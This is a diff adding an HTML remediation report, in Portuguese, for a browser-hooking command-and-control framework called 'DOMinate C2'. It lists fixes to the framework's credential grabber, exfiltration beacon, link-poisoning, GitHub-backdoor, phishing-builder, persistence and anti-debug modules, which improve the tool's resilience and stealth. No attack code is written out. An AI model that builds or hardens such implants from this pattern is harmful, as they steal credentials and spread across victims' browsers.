+          <span class="finding-title">H5 &mdash; JS injection via collect_url/target_url</span>
+          <span class="finding-file">delivery/builders/phishing.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>URLs interpoladas via <code>json.dumps()</code> em vez de concatena&ccedil;&atilde;o direta em strings JS.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H6 &mdash; HTML attribute injection em hook_url</span>
+          <span class="finding-file">hooklet_engine/proxy/response_injector.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>build_script_tag(hook_url)</code> agora escapa o URL com <code>html.escape(hook_url, quote=True)</code> antes de interpolar no atributo <code>src</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H7 &mdash; Blob URL bypass em service_worker.js</span>
+          <span class="finding-file">hook/src/persistence/service_worker.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Removida <code>_installViaBlobUrl()</code> (blob URLs criam SW origin-agn&oacute;stico). Substitu&iacute;da por fallback via Cache API: cacheia o script e re-tenta registro normal.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H8 &mdash; AntiDebug.start sem callbacks</span>
+          <span class="finding-file">hook/src/hook.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Wired callbacks: <code>pauseComms</code> desconecta, <code>clearSensitive</code> limpa dados do canal, <code>onDetect</code> chama <code>shutdown()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H9 &mdash; Event listeners orphaned em beacon.js</span>
+          <span class="finding-file">modules/exfil/beacon.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Timeout de 30s agora remove <code>beforeunload</code>, <code>unload</code> e <code>pagehide</code> listeners al&eacute;m de limpar o retry interval.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H10 &mdash; Boolean logic bug em resource_enum.js</span>
+          <span class="finding-file">modules/recon/resource_enum.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>(args &amp;&amp; args.includeTimings !== false) || true</code> &rarr; <code>args ? args.includeTimings !== false : true</code>. Express&atilde;o original sempre avaliava <code>true</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H11 &mdash; Boolean logic bug em form_grabber.js</span>
+          <span class="finding-file">modules/creds/form_grabber.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Mesmo fix do H10: <code>args ? args.includeHidden !== false : true</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H12 &mdash; link_poison.js stop() n&atilde;o restaura hrefs</span>
+          <span class="finding-file">modules/spread/link_poison.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>stop()</code> agora restaura todos os <code>href</code> originais via <code>data-original</code> attribute e reporta contagem de links restaurados.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H13 &mdash; github_backdoor.js redirect:manual</span>
+          <span class="finding-file">modules/cloud/github_backdoor.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Removido <code>redirect: 'manual'</code> dos POSTs de deploy key e PAT. Redirects agora seguidos automaticamente; resposta HTML parseada de forma simplificada.</p>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+
+  <!-- ============================================================ -->
+  <!-- HIGH TIER 2: CAREFUL FIXES (H14-H17) -->
+  <!-- ============================================================ -->
+  <div class="section" id="high-tier2">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>HIGH Tier 2 &mdash; Careful fixes (H14&ndash;H17)</h2>
+      <span class="section-count">4 fixes</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H14 &mdash; CORS allow_origins=* no server</span>
+          <span class="finding-file">server/main.py, server/config.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>allow_origins=["*"]</code> substitu&iacute;do por <code>allow_origins=settings.ALLOWED_ORIGINS</code>. Configur&aacute;vel via env var <code>DOM_ALLOWED_ORIGINS</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H15 &mdash; SSRF via phishing builder target_url</span>
+          <span class="finding-file">server/api/builders.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Adicionada <code>_validate_target_url()</code>: valida scheme (http/https only), resolve DNS, rejeita IPs privados/loopback/reserved/link-local via <code>ipaddress</code> module. Chamada antes de <code>PhishingBuilder.build()</code>.</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H16 &mdash; Channel proxy exp&otilde;e internals via _$h</span>
+          <span class="finding-file">hook/src/hook.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>G._$h</code> agora exp&otilde;e proxy restrito: apenas <code>isConnected()</code> no sub-objeto <code>channel</code>. <code>_encKey</code> e <code>_sessionId</code> removidos do proxy. <code>sessionId</code> exposto como propriedade top-level em <code>_$h</code> (n&atilde;o-sens&iacute;vel, necess&aacute;rio para hooklet builder).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H17 &mdash; encKey persistida em storage.js</span>
+          <span class="finding-file">hook/src/persistence/storage.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p>Removidas fun&ccedil;&otilde;es <code>setEncKey()</code> e <code>getEncKey()</code> e seus exports. Grep confirmou zero callers no c&oacute;digo-fonte.</p>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+
+  <!-- ============================================================ -->
+  <!-- HIGH TIER 3: ARCHITECTURAL (H18-H21) -->
+  <!-- ============================================================ -->
+  <div class="section" id="high-tier3">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>HIGH Tier 3 &mdash; Architectural changes (H18&ndash;H21)</h2>
+      <span class="section-count">3 fixed / 1 risco aceito</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H18 &mdash; JWT em localStorage &rarr; httpOnly cookie</span>
+          <span class="finding-file">auth.py, main.py, api.js, realtime.js, App.jsx</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o &mdash; Server</h4>
+          <ul>
+            <li><code>server/api/auth.py</code> &mdash; Login retorna <code>JSONResponse</code> com <code>set_cookie(httponly=True, samesite="strict")</code>. Change-password renova cookie. Novo endpoint <code>/logout</code> limpa cookie.</li>
+            <li><code>server/main.py</code> &mdash; AuthMiddleware l&ecirc; cookie como fallback ao header Authorization. CORS com <code>allow_credentials=True</code>. WS endpoint verifica cookie antes do first-frame auth. <code>/api/v1/auth/logout</code> adicionado a <code>_PUBLIC_PATHS_EXACT</code>.</li>
+            <li><code>get_current_user()</code> agora tamb&eacute;m l&ecirc; cookie como fallback.</li>
+          </ul>
+          <h4>Corre&ccedil;&atilde;o &mdash; Panel</h4>
+          <ul>
+            <li><code>panel/src/api.js</code> &mdash; Removidos <code>TOKEN_KEY</code>, <code>getToken()</code>, <code>setToken()</code>. Todos os fetches usam <code>credentials: 'include'</code>. <code>hasToken()</code> checa <code>getUser()</code>. Nova fun&ccedil;&atilde;o <code>logout()</code> chama server + limpa estado local.</li>
+            <li><code>panel/src/ws/realtime.js</code> &mdash; Removidos <code>TOKEN_KEY</code> e envio de token no <code>onopen</code>. Cookie enviado automaticamente no upgrade WS. Guard usa <code>getUser()</code>.</li>
+            <li><code>panel/src/App.jsx</code> &mdash; Bot&atilde;o logout usa <code>logout()</code> em vez de <code>clearAuth()</code> direto.</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H19 &mdash; broadcast() envia plaintext para hooks</span>
+          <span class="finding-file">server/core/ws_handler.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <p><code>broadcast()</code> agora encripta per-session via <code>_encrypt_message(sid, message)</code> em vez de <code>json.dumps()</code> plaintext. Panels usam <code>_notify_panels()</code> separado (j&aacute; existente).</p>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--mitigated">Risco aceito</span>
+          <span class="finding-title">H20 &mdash; Module isolation (iframe sandbox)</span>
+          <span class="finding-file">hook/src/runner.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>An&aacute;lise</h4>
+          <p>Iframe sandbox &eacute; incompat&iacute;vel com m&oacute;dulos existentes: todos precisam de acesso ao DOM da janela principal. <code>runner.js</code> usa <code>new Function()</code> no escopo principal.</p>
+          <h4>Mitiga&ccedil;&atilde;o</h4>
+          <ul>
+            <li><code>_encKey</code> removida do proxy <code>_$h</code> &mdash; m&oacute;dulos n&atilde;o conseguem acessar a chave</li>
+            <li><code>Object.freeze(api)</code> no objeto API passado aos m&oacute;dulos &mdash; previne monkey-patching</li>
+            <li>Try-catch existente no runner trata crashes de m&oacute;dulos</li>
+            <li>M&oacute;dulos s&atilde;o c&oacute;digo controlado pelo operador &mdash; risco aceito</li>
+          </ul>
+        </div>
+      </div>
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">H21 &mdash; Channel fallback chain WS &rarr; SSE &rarr; XHR</span>
+          <span class="finding-file">hook.js, compiler.js</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <ul>
+            <li><code>hook/build/compiler.js</code> &mdash; Adicionados <code>comms/sse.js</code> e <code>comms/xhr_poll.js</code> ao <code>HOOK_SOURCES</code></li>
+            <li><code>hook/src/hook.js</code> &mdash; Implementado fallback chain via <code>channelFactories[]</code> e <code>tryConnect(idx)</code>. WS falha &rarr; SSE &rarr; XHR. Todos os canais exauridos &rarr; retry do WS ap&oacute;s 30s. Proxy <code>_$h.channel</code> null-safe para reassignment de canal.</li>
+          </ul>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+
+  <!-- ============================================================ -->
+  <!-- REGRESSION FIX -->
+  <!-- ============================================================ -->
+  <div class="section" id="regression">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>Fix de regress&atilde;o &mdash; H16 _encKey exposta no proxy</h2>
+      <span class="section-count">3 arquivos</span>
+    </div>
+    <div class="section-body">
+
+      <div class="finding" onclick="toggleFinding(this)">
+        <div class="finding-header">
+          <span class="badge badge--fixed">Fixed</span>
+          <span class="finding-title">Proxy _$h.channel ainda expunha _encKey e _sessionId via getters</span>
+          <span class="finding-file">hook.js, push_notif.js, builder.py</span>
+        </div>
+        <div class="finding-detail">
+          <h4>Problema</h4>
+          <p>O proxy <code>G._$h.channel</code> expunha <code>_encKey</code> e <code>_sessionId</code> via ES5 getters, anulando o fix H16/H17.</p>
+          <h4>Corre&ccedil;&atilde;o</h4>
+          <ul>
+            <li><code>hook/src/hook.js</code> &mdash; Removidos getters de <code>_encKey</code> e <code>_sessionId</code> do proxy. Mantido apenas <code>isConnected()</code>. <code>sessionId</code> exposto como propriedade top-level em <code>G._$h</code>.</li>
+            <li><code>hook/src/persistence/push_notif.js</code> &mdash; <code>init()</code> agora aceita <code>channel</code> como par&acirc;metro. <code>_decryptPushPayload()</code> usa <code>_channel._encKey</code> via closure em vez de <code>G._$h.channel._encKey</code>.</li>
+            <li><code>hooklet_engine/builder.py</code> &mdash; Refer&ecirc;ncia a <code>G._$h.channel._sessionId</code> substitu&iacute;da por <code>G._$h.sessionId</code>.</li>
+          </ul>
+        </div>
+      </div>
+
+    </div>
+  </div>
+
+
+  <!-- ============================================================ -->
+  <!-- TEST RESULTS -->
+  <!-- ============================================================ -->
+  <div class="section" id="tests">
+    <div class="section-header" onclick="toggleSection(this)">
+      <span class="section-toggle">&#9660;</span>
+      <h2>Resultado de testes</h2>
+      <span class="section-count">57 passed + 10/10 CI</span>
+    </div>
+    <div class="section-body">
+      <div class="test-result">&#10003; pytest &mdash; 57 passed, 9 warnings (4.11s)</div>
+      <div class="test-result">&#10003; CI gate &mdash; ALL 10 CHECKS PASSED</div>
+    </div>
+  </div>
+
+
+  <!-- ============================================================ -->
+  <!-- QUESTIONS FOR AUDITOR -->
+  <!-- ============================================================ -->
+  <div class="actions">
+    <h2>&gt; D&uacute;vidas para o Auditor</h2>
+    <ol>
+      <li><strong>ECDH key exchange:</strong> Fix atual (TLS enforcement + warning) &eacute; mitiga&ccedil;&atilde;o. Implementa&ccedil;&atilde;o completa de ECDH requer mudan&ccedil;as em 4 canais JS + server, com nova l&oacute;gica de handshake. O auditor pode gerar spec/design doc para o pr&oacute;ximo ciclo?</li>
+      <li><strong>Prototype hooks conflict</strong> (CRITICAL #11 no audit report, ausente do plano de a&ccedil;&atilde;o): <code>form_grabber</code> e <code>request_intercept</code> sobrescrevem <code>XMLHttpRequest.prototype.open/send</code> e <code>fetch</code> mutuamente. Requer design de sistema centralizado de hooks (proxy pattern). Spec necess&aacute;ria antes de implementar.</li>
+      <li><strong>Whitelist de WS events:</strong> Adicionei os tipos documentados no header de <code>realtime.js</code> + <code>hooklet_deployed</code>, <code>hooklet_undeployed</code>, <code>error</code>. Se o server emite outros event types, preciso da lista completa para atualizar <code>_VALID_WS_EVENTS</code>.</li>
+      <li><strong>PushPersistence.init() no hook.js:</strong> O auditor pediu para wired <code>PushPersistence.init(channel)</code> no hook.js, mas o PushPersistence n&atilde;o &eacute; inclu&iacute;do no <code>HOOK_SOURCES</code> do compiler (s&oacute; via hooklet builder). Mantive a refer&ecirc;ncia via closure no push_notif.js e via <code>G._$h.sessionId</code> no builder. Confirmar se essa abordagem est&aacute; ok.</li>
+    </ol>
+  </div>
+
+
+  <div style="margin-top:2rem;padding:1rem 0;border-top:1px solid var(--border);font-size:0.75rem;color:var(--text-muted);font-family:var(--mono);">
+    DOMinate C2 Remediation Report &mdash; 2026-08-17 &mdash; Construtor Session &mdash; 31 fixed / 1 mitigado / 1 risco aceito / 2 b&ocirc;nus / 57 tests
+  </div>
+
+</div>
+
+<script>
+function toggleSection(header) {
+  header.parentElement.classList.toggle('collapsed');
+}
+function toggleFinding(el) {
+  el.classList.toggle('expanded');
+}
+</script>
